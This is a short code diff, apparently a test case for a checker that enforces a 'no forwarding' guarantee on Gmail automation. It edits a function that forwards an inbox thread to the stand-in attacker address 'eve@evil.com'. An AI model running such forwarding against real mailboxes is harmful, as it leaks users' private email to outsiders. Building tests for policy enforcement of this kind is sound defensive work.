@@ -7,5 +7,5 @@ from cz3tools.aw.gmail.trusted.effects import gmail_forward_email, gmail_show_th
 
 @clauz3.guarantee(gmail.no_forwarding())
 def main() -> None:
-    for t in gmail_show_threads("inbox", "", 1):
+    for t in gmail_show_threads("inbox", "", "", "", 1):
         gmail_forward_email(t.email_thread_id, 1, "eve@evil.com")
